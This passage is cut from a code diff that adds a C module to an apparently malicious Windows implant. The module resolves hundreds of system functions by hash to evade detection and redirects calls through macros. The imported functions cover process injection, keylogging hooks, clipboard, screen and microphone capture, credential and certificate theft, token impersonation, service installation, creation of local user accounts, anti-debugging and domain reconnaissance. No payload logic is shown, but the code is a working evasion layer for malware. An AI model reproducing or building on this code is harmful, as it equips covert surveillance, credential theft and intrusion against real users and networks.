+    RESOLVE_API(HASH_NTDLL, HASH_NtQueryInformationProcess,  pNtQueryInformationProcess);
+    RESOLVE_API(HASH_NTDLL, HASH_NtQuerySystemInformation,   pNtQuerySystemInformation);
+    RESOLVE_API(HASH_NTDLL, HASH_NtQueueApcThread,           pNtQueueApcThread);
+    RESOLVE_API(HASH_NTDLL, HASH_NtSetInformationFile,       pNtSetInformationFile);
+    RESOLVE_API(HASH_NTDLL, HASH_NtUnmapViewOfSection,       pNtUnmapViewOfSection);
+    RESOLVE_API(HASH_NTDLL, HASH_NtWriteVirtualMemory,       pNtWriteVirtualMemory);
+    RESOLVE_API(HASH_NTDLL, HASH_RtlAddFunctionTable,        pRtlAddFunctionTable);
+    RESOLVE_API(HASH_NTDLL, HASH_RtlCaptureContext,          pRtlCaptureContext);
+    RESOLVE_API(HASH_NTDLL, HASH_RtlCreateProcessParametersEx, pRtlCreateProcessParametersEx);
+    RESOLVE_API(HASH_NTDLL, HASH_RtlInitUnicodeString,       pRtlInitUnicodeString);
+    /* ── gdi32 ──────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_GDI32, HASH_BitBlt,                     pBitBlt);
+    RESOLVE_API(HASH_GDI32, HASH_CreateCompatibleBitmap,     pCreateCompatibleBitmap);
+    RESOLVE_API(HASH_GDI32, HASH_CreateCompatibleDC,         pCreateCompatibleDC);
+    RESOLVE_API(HASH_GDI32, HASH_DeleteDC,                   pDeleteDC);
+    RESOLVE_API(HASH_GDI32, HASH_DeleteObject,               pDeleteObject);
+    RESOLVE_API(HASH_GDI32, HASH_GetDIBits,                  pGetDIBits);
+    RESOLVE_API(HASH_GDI32, HASH_GetObjectA,                 pGetObjectA);
+    RESOLVE_API(HASH_GDI32, HASH_SelectObject,               pSelectObject);
+    RESOLVE_API(HASH_GDI32, HASH_SetStretchBltMode,          pSetStretchBltMode);
+    RESOLVE_API(HASH_GDI32, HASH_StretchBlt,                 pStretchBlt);
+    /* ── winmm ──────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_WINMM, HASH_waveInAddBuffer,            pwaveInAddBuffer);
+    RESOLVE_API(HASH_WINMM, HASH_waveInClose,                pwaveInClose);
+    RESOLVE_API(HASH_WINMM, HASH_waveInOpen,                 pwaveInOpen);
+    RESOLVE_API(HASH_WINMM, HASH_waveInPrepareHeader,        pwaveInPrepareHeader);
+    RESOLVE_API(HASH_WINMM, HASH_waveInReset,                pwaveInReset);
+    RESOLVE_API(HASH_WINMM, HASH_waveInStart,                pwaveInStart);
+    RESOLVE_API(HASH_WINMM, HASH_waveInStop,                 pwaveInStop);
+    RESOLVE_API(HASH_WINMM, HASH_waveInUnprepareHeader,      pwaveInUnprepareHeader);
+    /* ── netapi32 ───────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_NETAPI32, HASH_DsGetDcNameA,            pDsGetDcNameA);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetApiBufferFree,        pNetApiBufferFree);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetGetJoinInformation,   pNetGetJoinInformation);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetLocalGroupAddMembers, pNetLocalGroupAddMembers);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetSessionEnum,          pNetSessionEnum);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetShareEnum,            pNetShareEnum);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetUserAdd,              pNetUserAdd);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetUserModalsGet,        pNetUserModalsGet);
+    RESOLVE_API(HASH_NETAPI32, HASH_NetWkstaUserEnum,        pNetWkstaUserEnum);
+    /* ── iphlpapi ───────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_IPHLPAPI, HASH_GetAdaptersInfo,         pGetAdaptersInfo);
+    RESOLVE_API(HASH_IPHLPAPI, HASH_GetIpAddrTable,          pGetIpAddrTable);
+    RESOLVE_API(HASH_IPHLPAPI, HASH_GetIpNetTable,           pGetIpNetTable);
+    RESOLVE_API(HASH_IPHLPAPI, HASH_GetTcpTable,             pGetTcpTable);
+    RESOLVE_API(HASH_IPHLPAPI, HASH_SendARP,                 pSendARP);
+    /* ── crypt32 ────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_CRYPT32, HASH_CertAddCertificateContextToStore, pCertAddCertificateContextToStore);
+    RESOLVE_API(HASH_CRYPT32, HASH_CertCloseStore,           pCertCloseStore);
+    RESOLVE_API(HASH_CRYPT32, HASH_CertEnumCertificatesInStore, pCertEnumCertificatesInStore);
+    RESOLVE_API(HASH_CRYPT32, HASH_CertGetEnhancedKeyUsage,  pCertGetEnhancedKeyUsage);
+    RESOLVE_API(HASH_CRYPT32, HASH_CertNameToStrA,           pCertNameToStrA);
+    RESOLVE_API(HASH_CRYPT32, HASH_CertOpenStore,            pCertOpenStore);
+    RESOLVE_API(HASH_CRYPT32, HASH_CertOpenSystemStoreA,     pCertOpenSystemStoreA);
+    RESOLVE_API(HASH_CRYPT32, HASH_CryptAcquireCertificatePrivateKey, pCryptAcquireCertificatePrivateKey);
+    RESOLVE_API(HASH_CRYPT32, HASH_CryptBinaryToStringA,     pCryptBinaryToStringA);
+    RESOLVE_API(HASH_CRYPT32, HASH_CryptStringToBinaryA,     pCryptStringToBinaryA);
+    RESOLVE_API(HASH_CRYPT32, HASH_PFXExportCertStoreEx,     pPFXExportCertStoreEx);
+    /* ── shell32 ────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_SHELL32, HASH_DragQueryFileA,           pDragQueryFileA);
+    RESOLVE_API(HASH_SHELL32, HASH_ShellExecuteExA,          pShellExecuteExA);
+    RESOLVE_API(HASH_SHELL32, HASH_SHGetFolderPathA,         pSHGetFolderPathA);
+    /* ── ole32 ──────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_OLE32, HASH_CLSIDFromString,            pCLSIDFromString);
+    RESOLVE_API(HASH_OLE32, HASH_CoCreateInstance,           pCoCreateInstance);
+    RESOLVE_API(HASH_OLE32, HASH_CoGetObject,                pCoGetObject);
+    RESOLVE_API(HASH_OLE32, HASH_CoInitialize,               pCoInitialize);
+    RESOLVE_API(HASH_OLE32, HASH_CoInitializeEx,             pCoInitializeEx);
+    RESOLVE_API(HASH_OLE32, HASH_CoSetProxyBlanket,          pCoSetProxyBlanket);
+    RESOLVE_API(HASH_OLE32, HASH_CoUninitialize,             pCoUninitialize);
+    RESOLVE_API(HASH_OLE32, HASH_CreateStreamOnHGlobal,      pCreateStreamOnHGlobal);
+    /* ── oleaut32 ───────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayAccessData,     pSafeArrayAccessData);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayCreate,         pSafeArrayCreate);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayDestroy,        pSafeArrayDestroy);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayGetElement,     pSafeArrayGetElement);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayGetLBound,      pSafeArrayGetLBound);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayGetUBound,      pSafeArrayGetUBound);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayPutElement,     pSafeArrayPutElement);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SafeArrayUnaccessData,   pSafeArrayUnaccessData);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SysAllocString,          pSysAllocString);
+    RESOLVE_API(HASH_OLEAUT32, HASH_SysFreeString,           pSysFreeString);
+    RESOLVE_API(HASH_OLEAUT32, HASH_VariantClear,            pVariantClear);
+    RESOLVE_API(HASH_OLEAUT32, HASH_VariantInit,             pVariantInit);
+    /* ── bcrypt ─────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptCloseAlgorithmProvider, pBCryptCloseAlgorithmProvider);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptCreateHash,          pBCryptCreateHash);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptDecrypt,             pBCryptDecrypt);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptDestroyHash,         pBCryptDestroyHash);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptDestroyKey,          pBCryptDestroyKey);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptEncrypt,             pBCryptEncrypt);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptExportKey,           pBCryptExportKey);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptFinalizeKeyPair,     pBCryptFinalizeKeyPair);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptFinishHash,          pBCryptFinishHash);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptGenerateKeyPair,     pBCryptGenerateKeyPair);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptGenerateSymmetricKey,pBCryptGenerateSymmetricKey);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptGenRandom,           pBCryptGenRandom);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptHashData,            pBCryptHashData);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptOpenAlgorithmProvider,pBCryptOpenAlgorithmProvider);
+    RESOLVE_API(HASH_BCRYPT, HASH_BCryptSetProperty,         pBCryptSetProperty);
+    /* ── secur32 ────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_SECUR32, HASH_AcquireCredentialsHandleA,pAcquireCredentialsHandleA);
+    RESOLVE_API(HASH_SECUR32, HASH_DeleteSecurityContext,    pDeleteSecurityContext);
+    RESOLVE_API(HASH_SECUR32, HASH_FreeContextBuffer,        pFreeContextBuffer);
+    RESOLVE_API(HASH_SECUR32, HASH_FreeCredentialsHandle,    pFreeCredentialsHandle);
+    RESOLVE_API(HASH_SECUR32, HASH_InitializeSecurityContextA,pInitializeSecurityContextA);
+    RESOLVE_API(HASH_SECUR32, HASH_LsaCallAuthenticationPackage, pLsaCallAuthenticationPackage);
+    RESOLVE_API(HASH_SECUR32, HASH_LsaConnectUntrusted,      pLsaConnectUntrusted);
+    RESOLVE_API(HASH_SECUR32, HASH_LsaDeregisterLogonProcess,pLsaDeregisterLogonProcess);
+    RESOLVE_API(HASH_SECUR32, HASH_LsaFreeReturnBuffer,      pLsaFreeReturnBuffer);
+    RESOLVE_API(HASH_SECUR32, HASH_LsaLookupAuthenticationPackage, pLsaLookupAuthenticationPackage);
+    /* ── winhttp ────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpAddRequestHeaders, pWinHttpAddRequestHeaders);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpCloseHandle,       pWinHttpCloseHandle);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpConnect,           pWinHttpConnect);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpCrackUrl,          pWinHttpCrackUrl);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpOpen,              pWinHttpOpen);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpOpenRequest,       pWinHttpOpenRequest);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpQueryDataAvailable,pWinHttpQueryDataAvailable);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpQueryHeaders,      pWinHttpQueryHeaders);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpReadData,          pWinHttpReadData);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpReceiveResponse,   pWinHttpReceiveResponse);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpSendRequest,       pWinHttpSendRequest);
+    RESOLVE_API(HASH_WINHTTP, HASH_WinHttpSetOption,         pWinHttpSetOption);
+    /* ── wininet ────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_WININET, HASH_HttpQueryInfoA,           pHttpQueryInfoA);
+    RESOLVE_API(HASH_WININET, HASH_HttpSendRequestA,         pHttpSendRequestA);
+    RESOLVE_API(HASH_WININET, HASH_InternetReadFile,         pInternetReadFile);
+    RESOLVE_API(HASH_WININET, HASH_InternetWriteFile,        pInternetWriteFile);
+    /* ── wldap32 ────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_initA,               pldap_initA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_simple_bind_sA,      pldap_simple_bind_sA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_bind_sA,             pldap_bind_sA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_set_option,          pldap_set_option);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_search_sA,           pldap_search_sA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_count_entries,       pldap_count_entries);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_first_entry,         pldap_first_entry);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_next_entry,          pldap_next_entry);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_get_dnA,             pldap_get_dnA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_get_valuesA,         pldap_get_valuesA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_get_values_lenA,     pldap_get_values_lenA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_msgfree,             pldap_msgfree);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_memfreeA,            pldap_memfreeA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_modify_sA,           pldap_modify_sA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_add_sA,              pldap_add_sA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_unbind,              pldap_unbind);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_value_freeA,         pldap_value_freeA);
+    RESOLVE_API(HASH_WLDAP32, HASH_ldap_value_free_len,      pldap_value_free_len);
+
+    return 0;
+}
+
+#define CreateFileA          g_api.pCreateFileA
+#define WriteFile            g_api.pWriteFile
+#define ReadFile             g_api.pReadFile
+#define CloseHandle          g_api.pCloseHandle
+#define VirtualAlloc         g_api.pVirtualAlloc
+#define VirtualProtect       g_api.pVirtualProtect
+#define VirtualFree          g_api.pVirtualFree
+#define CreateProcessA       g_api.pCreateProcessA
+#define GetProcAddress       g_api.pGetProcAddress
+#define LoadLibraryA         g_api.pLoadLibraryA
+#define Sleep                g_api.pSleep
+#define CreateThread         g_api.pCreateThread
+#define GetModuleHandleA     g_api.pGetModuleHandleA
+#define ExitProcess          g_api.pExitProcess
+#define GetLastError         g_api.pGetLastError
+#define FreeConsole          g_api.pFreeConsole
+#define WaitForSingleObject  g_api.pWaitForSingleObject
+#define CreateWaitableTimerA g_api.pCreateWaitableTimerA
+#define SetWaitableTimer     g_api.pSetWaitableTimer
+#define GetSystemInfo        g_api.pGetSystemInfo
+#define GlobalMemoryStatusEx g_api.pGlobalMemoryStatusEx
+#define GetTickCount64       g_api.pGetTickCount64
+#define IsDebuggerPresent    g_api.pIsDebuggerPresent
+#define GetCurrentProcess    g_api.pGetCurrentProcess
+#define FindWindowA          g_api.pFindWindowA
+#define GetUserNameA         g_api.pGetUserNameA
+#define GetComputerNameA     g_api.pGetComputerNameA
+#define VirtualAllocEx       g_api.pVirtualAllocEx
+#define WriteProcessMemory   g_api.pWriteProcessMemory
+#define CreateRemoteThread   g_api.pCreateRemoteThread
+#define OpenProcess          g_api.pOpenProcess
+#define CreateFileMappingA   g_api.pCreateFileMappingA
+#define MapViewOfFile        g_api.pMapViewOfFile
+#define UnmapViewOfFile      g_api.pUnmapViewOfFile
+#define HeapAlloc            g_api.pHeapAlloc
+#define HeapFree             g_api.pHeapFree
+#define GetProcessHeap       g_api.pGetProcessHeap
+#define WSAStartup                      g_api.pWSAStartup
+/* ── kernel32 original (missing from earlier set) ─────────────────────── */
+#define FlushInstructionCache           g_api.pFlushInstructionCache
+#define FreeLibrary                     g_api.pFreeLibrary
+/* ── kernel32 additions ─────────────────────────────────────────────────── */
+#define AddVectoredExceptionHandler     g_api.pAddVectoredExceptionHandler
+#define ConnectNamedPipe                g_api.pConnectNamedPipe
+#define CopyFileA                       g_api.pCopyFileA
+#define CreateDirectoryA                g_api.pCreateDirectoryA
+#define CreateEventA                    g_api.pCreateEventA
+#define CreateEventW                    g_api.pCreateEventW
+#define CreateMutexA                    g_api.pCreateMutexA
+#define CreateNamedPipeA                g_api.pCreateNamedPipeA
+#define CreatePipe                      g_api.pCreatePipe
+#define CreateProcessW                  g_api.pCreateProcessW
+#define CreateTimerQueueTimer           g_api.pCreateTimerQueueTimer
+#define CreateToolhelp32Snapshot        g_api.pCreateToolhelp32Snapshot
+/* DeleteFileA omitted: fileapi.h #define DeleteFile→DeleteFileA conflicts with
+   struct member 'BOOLEAN DeleteFile' in FILE_DISPOSITION_INFO_G (mod_loader) */
+#define DeleteFileW                     g_api.pDeleteFileW
+#define DeleteTimerQueueTimer           g_api.pDeleteTimerQueueTimer
+#define DisconnectNamedPipe             g_api.pDisconnectNamedPipe
+#define DuplicateHandle                 g_api.pDuplicateHandle
+#define ExpandEnvironmentStringsA       g_api.pExpandEnvironmentStringsA
+#define FileTimeToSystemTime            g_api.pFileTimeToSystemTime
+#define FindClose                       g_api.pFindClose
+#define FindFirstFileA                  g_api.pFindFirstFileA
+#define FindNextFileA                   g_api.pFindNextFileA
+#define FlushFileBuffers                g_api.pFlushFileBuffers
+#define GetCommandLineA                 g_api.pGetCommandLineA
+#define GetCurrentDirectoryA            g_api.pGetCurrentDirectoryA
+#define GetCurrentProcessId             g_api.pGetCurrentProcessId
+#define GetCurrentThread                g_api.pGetCurrentThread
+#define GetCurrentThreadId              g_api.pGetCurrentThreadId
+#define GetDriveTypeA                   g_api.pGetDriveTypeA
+#define GetEnvironmentVariableA         g_api.pGetEnvironmentVariableA
+#define GetExitCodeProcess              g_api.pGetExitCodeProcess
+#define GetExitCodeThread               g_api.pGetExitCodeThread
+#define GetFileAttributesA              g_api.pGetFileAttributesA
+#define GetFileAttributesExA            g_api.pGetFileAttributesExA
+#define GetFileSize                     g_api.pGetFileSize
+#define GetFileSizeEx                   g_api.pGetFileSizeEx
+#define GetFileTime                     g_api.pGetFileTime
+#define GetFullPathNameA                g_api.pGetFullPathNameA
+#define GetLogicalDrives                g_api.pGetLogicalDrives
+#define GetModuleFileNameA              g_api.pGetModuleFileNameA
+#define GetOverlappedResult             g_api.pGetOverlappedResult
+#define GetStdHandle                    g_api.pGetStdHandle
+#define GetSystemDirectoryA             g_api.pGetSystemDirectoryA
+#define GetSystemDirectoryW             g_api.pGetSystemDirectoryW
+#define GetSystemTimeAsFileTime         g_api.pGetSystemTimeAsFileTime
+#define GetTempPathA                    g_api.pGetTempPathA
+#define GetTempPathW                    g_api.pGetTempPathW
+#define GetThreadContext                g_api.pGetThreadContext
+#define GetTickCount                    g_api.pGetTickCount
+#define GetWindowsDirectoryA            g_api.pGetWindowsDirectoryA
+#define GlobalAlloc                     g_api.pGlobalAlloc
+#define GlobalLock                      g_api.pGlobalLock
+#define GlobalSize                      g_api.pGlobalSize
+#define GlobalUnlock                    g_api.pGlobalUnlock
+#define LocalFileTimeToFileTime         g_api.pLocalFileTimeToFileTime
+#define LocalFree                       g_api.pLocalFree
+#define Module32First                   g_api.pModule32First
+#define Module32Next                    g_api.pModule32Next
+#define MultiByteToWideChar             g_api.pMultiByteToWideChar
+#define OpenEventA                      g_api.pOpenEventA
+#define OpenMutexA                      g_api.pOpenMutexA
+#define OpenThread                      g_api.pOpenThread
+#define PeekNamedPipe                   g_api.pPeekNamedPipe
+#define Process32First                  g_api.pProcess32First
+#define Process32Next                   g_api.pProcess32Next
+#define QueryFullProcessImageNameA      g_api.pQueryFullProcessImageNameA
+#define QueryPerformanceCounter         g_api.pQueryPerformanceCounter
+#define QueryPerformanceFrequency       g_api.pQueryPerformanceFrequency
+#define ReadProcessMemory               g_api.pReadProcessMemory
+#define ReleaseMutex                    g_api.pReleaseMutex
+#define RemoveDirectoryA                g_api.pRemoveDirectoryA
+#define ResumeThread                    g_api.pResumeThread
+#define SetCurrentDirectoryA            g_api.pSetCurrentDirectoryA
+#define SetDllDirectoryA                g_api.pSetDllDirectoryA
+#define SetEndOfFile                    g_api.pSetEndOfFile
+#define SetEvent                        g_api.pSetEvent
+#define SetFileAttributesA              g_api.pSetFileAttributesA
+#define SetFilePointer                  g_api.pSetFilePointer
+#define SetFileTime                     g_api.pSetFileTime
+#define SetHandleInformation            g_api.pSetHandleInformation
+#define SetNamedPipeHandleState         g_api.pSetNamedPipeHandleState
+#define SetThreadContext                g_api.pSetThreadContext
+#define SuspendThread                   g_api.pSuspendThread
+#define SystemTimeToFileTime            g_api.pSystemTimeToFileTime
+#define TerminateProcess                g_api.pTerminateProcess
+#define TerminateThread                 g_api.pTerminateThread
+#define Thread32First                   g_api.pThread32First
+#define Thread32Next                    g_api.pThread32Next
+#define VirtualFreeEx                   g_api.pVirtualFreeEx
+#define VirtualProtectEx                g_api.pVirtualProtectEx
+#define WaitNamedPipeA                  g_api.pWaitNamedPipeA
+#define WideCharToMultiByte             g_api.pWideCharToMultiByte
+/* ── user32 additions ───────────────────────────────────────────────────── */
+#define CallNextHookEx                  g_api.pCallNextHookEx
+#define CloseClipboard                  g_api.pCloseClipboard
+#define DestroyWindow                   g_api.pDestroyWindow
+#define DispatchMessageA                g_api.pDispatchMessageA
+#define EmptyClipboard                  g_api.pEmptyClipboard
+#define GetAsyncKeyState                g_api.pGetAsyncKeyState
+#define GetClipboardData                g_api.pGetClipboardData
+#define GetClipboardSequenceNumber      g_api.pGetClipboardSequenceNumber
+#define GetDC                           g_api.pGetDC
+#define GetDesktopWindow                g_api.pGetDesktopWindow
+#define GetForegroundWindow             g_api.pGetForegroundWindow
+#define GetKeyboardLayout               g_api.pGetKeyboardLayout
+#define GetKeyState                     g_api.pGetKeyState
+#define GetSystemMetrics                g_api.pGetSystemMetrics
+#define GetWindowTextW                  g_api.pGetWindowTextW
+#define GetWindowThreadProcessId        g_api.pGetWindowThreadProcessId
+#define OpenClipboard                   g_api.pOpenClipboard
+#define PeekMessageA                    g_api.pPeekMessageA
+#define ReleaseDC                       g_api.pReleaseDC
+#define SendInput                       g_api.pSendInput
+#define SendMessageA                    g_api.pSendMessageA
+#define SetClipboardData                g_api.pSetClipboardData
+#define SetWindowsHookExA               g_api.pSetWindowsHookExA
+#define ToUnicodeEx                     g_api.pToUnicodeEx
+#define TranslateMessage                g_api.pTranslateMessage
+#define UnhookWindowsHookEx             g_api.pUnhookWindowsHookEx
+/* ── advapi32 additions ─────────────────────────────────────────────────── */
+#define AdjustTokenPrivileges           g_api.pAdjustTokenPrivileges
+#define AllocateAndInitializeSid        g_api.pAllocateAndInitializeSid
+#define ChangeServiceConfig2A           g_api.pChangeServiceConfig2A
+#define ChangeServiceConfigA            g_api.pChangeServiceConfigA
+#define CheckTokenMembership            g_api.pCheckTokenMembership
+#define CloseServiceHandle              g_api.pCloseServiceHandle
+#define ControlService                  g_api.pControlService
+#define CreateProcessAsUserA            g_api.pCreateProcessAsUserA
+#define CreateProcessWithTokenW         g_api.pCreateProcessWithTokenW
+#define CreateServiceA                  g_api.pCreateServiceA
+#define CryptAcquireContextA            g_api.pCryptAcquireContextA
+#define CryptGenRandom                  g_api.pCryptGenRandom
+#define CryptReleaseContext             g_api.pCryptReleaseContext
+#define CryptUnprotectData              g_api.pCryptUnprotectData
+#define DeleteService                   g_api.pDeleteService
+#define DuplicateTokenEx                g_api.pDuplicateTokenEx
+#define FreeSid                         g_api.pFreeSid
+#define GetTokenInformation             g_api.pGetTokenInformation
+#define ImpersonateLoggedOnUser         g_api.pImpersonateLoggedOnUser
+#define LogonUserA                      g_api.pLogonUserA
+#define LookupAccountSidA               g_api.pLookupAccountSidA
+#define LookupPrivilegeNameA            g_api.pLookupPrivilegeNameA
+#define LookupPrivilegeValueA           g_api.pLookupPrivilegeValueA
+#define OpenProcessToken                g_api.pOpenProcessToken
+#define OpenSCManagerA                  g_api.pOpenSCManagerA
+#define OpenServiceA                    g_api.pOpenServiceA
+#define QueryServiceStatusEx            g_api.pQueryServiceStatusEx
+#define RegCloseKey                     g_api.pRegCloseKey
+#define RegConnectRegistryA             g_api.pRegConnectRegistryA
+#define RegCreateKeyExA                 g_api.pRegCreateKeyExA
+#define RegDeleteKeyA                   g_api.pRegDeleteKeyA
+#define RegDeleteTreeA                  g_api.pRegDeleteTreeA
+#define RegDeleteValueA                 g_api.pRegDeleteValueA
+#define RegEnumKeyA                     g_api.pRegEnumKeyA
+#define RegEnumKeyExA                   g_api.pRegEnumKeyExA
+#define RegEnumValueA                   g_api.pRegEnumValueA
+#define RegLoadKeyA                     g_api.pRegLoadKeyA
+#define RegOpenKeyExA                   g_api.pRegOpenKeyExA
+#define RegQueryInfoKeyA                g_api.pRegQueryInfoKeyA
+#define RegQueryValueExA                g_api.pRegQueryValueExA
+#define RegQueryValueExW                g_api.pRegQueryValueExW
+#define RegSaveKeyA                     g_api.pRegSaveKeyA
+#define RegSetValueExA                  g_api.pRegSetValueExA
+#define RegUnLoadKeyA                   g_api.pRegUnLoadKeyA
+#define RevertToSelf                    g_api.pRevertToSelf
+#define StartServiceA                   g_api.pStartServiceA
+/* ── ws2_32 additions ───────────────────────────────────────────────────── */
+#define WSACleanup                      g_api.pWSACleanup
+#define WSAGetLastError                 g_api.pWSAGetLastError
+#define accept                          g_api.paccept
+#define bind                            g_api.pbind
+#define closesocket                     g_api.pclosesocket
+#define connect                         g_api.pconnect
+#define freeaddrinfo                    g_api.pfreeaddrinfo
+#define getaddrinfo                     g_api.pgetaddrinfo
+#define gethostbyname                   g_api.pgethostbyname
+#define getsockopt                      g_api.pgetsockopt
+#define inet_addr                       g_api.pinet_addr
+#define inet_ntoa                       g_api.pinet_ntoa
+#define ioctlsocket                     g_api.pioctlsocket
+#define listen                          g_api.plisten
+#define recv                            g_api.precv
+#define recvfrom                        g_api.precvfrom
+#define select                          g_api.pselect
+#define send                            g_api.psend
+#define sendto                          g_api.psendto
+#define setsockopt                      g_api.psetsockopt
+#define socket                          g_api.psocket
+/* ── ntdll — no #define redirects: all callers resolve via GetProcAddress into
+   local variables with these same names; a macro redirect would corrupt those
+   declarations.  The g_api fields are still resolved by api_hash_init(). ── */
+/* ── gdi32 ──────────────────────────────────────────────────────────────── */
+#define BitBlt                          g_api.pBitBlt
+#define CreateCompatibleBitmap          g_api.pCreateCompatibleBitmap
+#define CreateCompatibleDC              g_api.pCreateCompatibleDC
+#define DeleteDC                        g_api.pDeleteDC
+#define DeleteObject                    g_api.pDeleteObject
+#define GetDIBits                       g_api.pGetDIBits
+/* GetObjectA omitted: wingdi.h #define GetObject→GetObjectA conflicts with wbemcli.h COM vtable call sites */
+#define SelectObject                    g_api.pSelectObject
+#define SetStretchBltMode               g_api.pSetStretchBltMode
+#define StretchBlt                      g_api.pStretchBlt
+/* ── winmm ──────────────────────────────────────────────────────────────── */
+#define waveInAddBuffer                 g_api.pwaveInAddBuffer
+#define waveInClose                     g_api.pwaveInClose
+#define waveInOpen                      g_api.pwaveInOpen
+#define waveInPrepareHeader             g_api.pwaveInPrepareHeader
+#define waveInReset                     g_api.pwaveInReset
+#define waveInStart                     g_api.pwaveInStart
+#define waveInStop                      g_api.pwaveInStop
+#define waveInUnprepareHeader           g_api.pwaveInUnprepareHeader
+/* ── netapi32 ───────────────────────────────────────────────────────────── */
+#define DsGetDcNameA                    g_api.pDsGetDcNameA
+#define NetApiBufferFree                g_api.pNetApiBufferFree
+#define NetGetJoinInformation           g_api.pNetGetJoinInformation
+#define NetLocalGroupAddMembers         g_api.pNetLocalGroupAddMembers
+#define NetSessionEnum                  g_api.pNetSessionEnum
+#define NetShareEnum                    g_api.pNetShareEnum
+#define NetUserAdd                      g_api.pNetUserAdd
+#define NetUserModalsGet                g_api.pNetUserModalsGet
+#define NetWkstaUserEnum                g_api.pNetWkstaUserEnum
+/* ── iphlpapi ───────────────────────────────────────────────────────────── */
+#define GetAdaptersInfo                 g_api.pGetAdaptersInfo
+#define GetIpAddrTable                  g_api.pGetIpAddrTable
+#define GetIpNetTable                   g_api.pGetIpNetTable
+#define GetTcpTable                     g_api.pGetTcpTable
+#define SendARP                         g_api.pSendARP
+/* ── crypt32 ────────────────────────────────────────────────────────────── */
+#define CertAddCertificateContextToStore g_api.pCertAddCertificateContextToStore
+#define CertCloseStore                  g_api.pCertCloseStore
+#define CertEnumCertificatesInStore     g_api.pCertEnumCertificatesInStore
+#define CertGetEnhancedKeyUsage         g_api.pCertGetEnhancedKeyUsage
+#define CertNameToStrA                  g_api.pCertNameToStrA
+#define CertOpenStore                   g_api.pCertOpenStore
+#define CertOpenSystemStoreA            g_api.pCertOpenSystemStoreA
+#define CryptAcquireCertificatePrivateKey g_api.pCryptAcquireCertificatePrivateKey
+#define CryptBinaryToStringA            g_api.pCryptBinaryToStringA
+#define CryptStringToBinaryA            g_api.pCryptStringToBinaryA
+#define PFXExportCertStoreEx            g_api.pPFXExportCertStoreEx
+/* ── shell32 ────────────────────────────────────────────────────────────── */
+#define DragQueryFileA                  g_api.pDragQueryFileA
+#define ShellExecuteExA                 g_api.pShellExecuteExA
+#define SHGetFolderPathA                g_api.pSHGetFolderPathA
+/* ── ole32 ──────────────────────────────────────────────────────────────── */
+#define CLSIDFromString                 g_api.pCLSIDFromString
+#define CoCreateInstance                g_api.pCoCreateInstance
+#define CoGetObject                     g_api.pCoGetObject
+#define CoInitialize                    g_api.pCoInitialize
+#define CoInitializeEx                  g_api.pCoInitializeEx
+#define CoSetProxyBlanket               g_api.pCoSetProxyBlanket
